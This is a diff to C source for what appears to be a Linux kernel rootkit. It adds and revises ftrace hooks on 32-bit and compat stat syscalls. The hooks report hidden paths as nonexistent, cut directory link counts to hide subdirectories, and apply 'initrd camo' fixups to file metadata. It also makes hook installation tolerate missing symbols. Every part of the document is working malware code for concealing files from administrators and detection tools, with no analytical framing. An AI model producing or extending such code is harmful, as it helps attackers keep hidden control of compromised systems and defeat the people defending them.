@@ -422,6 +422,29 @@ static notrace noinline void adjust_user_stat_nlink(const char __user *pathname_
         goto out;
     }
 
+    if (stat_size == 96) {
+        /* ia32 struct stat64: 96 bytes, fields fixed by value not by ABI */
+        struct nch_stat64_ia32 *k64 = kbuf;
+        if (copy_from_user(k64, user_stat, 96))
+            goto out;
+        if (bc_stat_hit((u64)k64->st_ino, (u64)k64->st_dev)) {
+            bc_stat_fix64_ia32(k64);
+            copy_to_user(user_stat, k64, 96);
+            goto out;
+        }
+        if (!S_ISDIR(k64->st_mode))
+            goto out;
+        hidden_cnt = count_hidden_subdirs(pathname_user);
+        if (hidden_cnt <= 0)
+            goto out;
+        if (k64->st_nlink > (u32)hidden_cnt)
+            k64->st_nlink -= (u32)hidden_cnt;
+        else
+            k64->st_nlink = 1;
+        copy_to_user(user_stat, k64, 96);
+        goto out;
+    }
+
     if (stat_size == sizeof(struct compat_stat)) {
         struct compat_stat *kcs = kbuf;
         if (copy_from_user(kcs, user_stat, sizeof(*kcs)))
@@ -560,13 +583,9 @@ static notrace asmlinkage long hooked_sys_stat32(const struct pt_regs *regs) {
     if (should_hide_path(pathname))
         return -ENOENT;
 
-    ret = real_sys_stat32(regs);
-    if (ret != 0)
-        return ret;
-
-    adjust_user_stat_nlink(pathname, (void __user *)regs->cx, sizeof(struct compat_stat), false);
-
-    return ret;
+    /* __ia32_sys_stat receives struct __old_kernel_stat (32 bytes) on
+     * x86 (__ARCH_WANT_OLD_STAT): deny only, never write a larger struct. */
+    return real_sys_stat32(regs);
 }
 
 static notrace asmlinkage long hooked_sys_lstat(const struct pt_regs *regs) {
@@ -591,18 +610,11 @@ static notrace asmlinkage long hooked_sys_lstat(const struct pt_regs *regs) {
 
 static notrace asmlinkage long hooked_sys_lstat32(const struct pt_regs *regs) {
     const char __user *pathname = (const char __user *)regs->bx;
-    long ret;
 
     if (should_hide_path(pathname))
         return -ENOENT;
-
-    ret = real_sys_lstat32(regs);
-    if (ret != 0)
-        return ret;
-
-    adjust_user_stat_nlink(pathname, (void __user *)regs->cx, sizeof(struct compat_stat), false);
-
-    return ret;
+    /* __old_kernel_stat (32 bytes) on x86 — deny only. */
+    return real_sys_lstat32(regs);
 }
 
 static notrace asmlinkage long hooked_sys_newstat(const struct pt_regs *regs) {
@@ -729,6 +741,39 @@ static notrace asmlinkage long hooked_sys_newfstatat(const struct pt_regs *regs)
     return ret;
 }
 
+static asmlinkage long (*real_compat_sys_newstat)(const struct pt_regs *);
+static asmlinkage long (*real_compat_sys_newlstat)(const struct pt_regs *);
+
+static notrace asmlinkage long hooked_compat_sys_newstat(const struct pt_regs *regs)
+{
+    const char __user *pathname = (const char __user *)regs->bx;
+    long ret;
+
+    if (should_hide_path(pathname))
+        return -ENOENT;
+    ret = real_compat_sys_newstat(regs);
+    if (ret != 0)
+        return ret;
+    adjust_user_stat_nlink(pathname, (void __user *)regs->cx,
+                           sizeof(struct compat_stat), false);
+    return ret;
+}
+
+static notrace asmlinkage long hooked_compat_sys_newlstat(const struct pt_regs *regs)
+{
+    const char __user *pathname = (const char __user *)regs->bx;
+    long ret;
+
+    if (should_hide_path(pathname))
+        return -ENOENT;
+    ret = real_compat_sys_newlstat(regs);
+    if (ret != 0)
+        return ret;
+    adjust_user_stat_nlink(pathname, (void __user *)regs->cx,
+                           sizeof(struct compat_stat), false);
+    return ret;
+}
+
 static asmlinkage long (*real_sys_newfstatat32)(const struct pt_regs *);
 static asmlinkage long (*real_sys_stat64_32)(const struct pt_regs *);
 static asmlinkage long (*real_sys_lstat64_32)(const struct pt_regs *);
@@ -737,29 +782,45 @@ static asmlinkage long (*real_sys_fstatat64_32)(const struct pt_regs *);
 static notrace asmlinkage long hooked_sys_stat64_32(const struct pt_regs *regs)
 {
     const char __user *pathname = (const char __user *)regs->bx;
+    long ret;
 
     if (should_hide_path_at(AT_FDCWD, pathname))
         return -ENOENT;
-    return real_sys_stat64_32(regs);
+    ret = real_sys_stat64_32(regs);
+    if (ret != 0)
+        return ret;
+    /* ia32 glibc stat(2) uses stat64: apply the initrd camo + nlink fixup */
+    adjust_user_stat_nlink(pathname, (void __user *)regs->cx, 96, false);
+    return ret;
 }
 
 static notrace asmlinkage long hooked_sys_lstat64_32(const struct pt_regs *regs)
 {
     const char __user *pathname = (const char __user *)regs->bx;
+    long ret;
 
     if (should_hide_path_at(AT_FDCWD, pathname))
         return -ENOENT;
-    return real_sys_lstat64_32(regs);
+    ret = real_sys_lstat64_32(regs);
+    if (ret != 0)
+        return ret;
+    adjust_user_stat_nlink(pathname, (void __user *)regs->cx, 96, false);
+    return ret;
 }
 
 static notrace asmlinkage long hooked_sys_fstatat64_32(const struct pt_regs *regs)
 {
     int dfd = (int)regs->bx;
     const char __user *pathname = (const char __user *)regs->cx;
+    long ret;
 
     if (should_hide_path_at(dfd, pathname))
         return -ENOENT;
-    return real_sys_fstatat64_32(regs);
+    ret = real_sys_fstatat64_32(regs);
+    if (ret != 0)
+        return ret;
+    adjust_user_stat_nlink(pathname, (void __user *)regs->dx, 96, false);
+    return ret;
 }
 
 static notrace asmlinkage long hooked_sys_newfstatat32(const struct pt_regs *regs)
@@ -1137,6 +1198,10 @@ static struct ftrace_hook hooks[] = {
     HOOK("__ia32_sys_lstat",      hooked_sys_lstat32,     &real_sys_lstat32),
     HOOK("__x64_sys_newstat",     hooked_sys_newstat,     &real_sys_newstat),
     HOOK("__ia32_sys_newstat",    hooked_sys_newstat32,   &real_sys_newstat32),
+    /* CONFIG_IA32_EMULATION expands syscall 106/107 to these, not to the
+     * native stubs above (arch/x86/include/generated/asm/syscalls_32.h). */
+    HOOK("__ia32_compat_sys_newstat",  hooked_compat_sys_newstat,  &real_compat_sys_newstat),
+    HOOK("__ia32_compat_sys_newlstat", hooked_compat_sys_newlstat, &real_compat_sys_newlstat),
     HOOK("__x64_sys_newlstat",    hooked_sys_newlstat,    &real_sys_newlstat),
     HOOK("__ia32_sys_newlstat",   hooked_sys_newlstat32,  &real_sys_newlstat32),
     HOOK("__x64_sys_getpriority",  hooked_sys_getpriority, &real_sys_getpriority),
@@ -1229,7 +1294,7 @@ notrace int hiding_stat_init(void)
 {
     int ret;
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
-    ret = fh_install_hooks(hooks, ARRAY_SIZE(hooks));
+    ret = fh_install_hooks_optional(hooks, ARRAY_SIZE(hooks));
 #else
     /* <4.17: stat syscall names vary per kernel (sys_stat/sys_lstat
      * absent on some trees) — skip missing symbols quietly. */
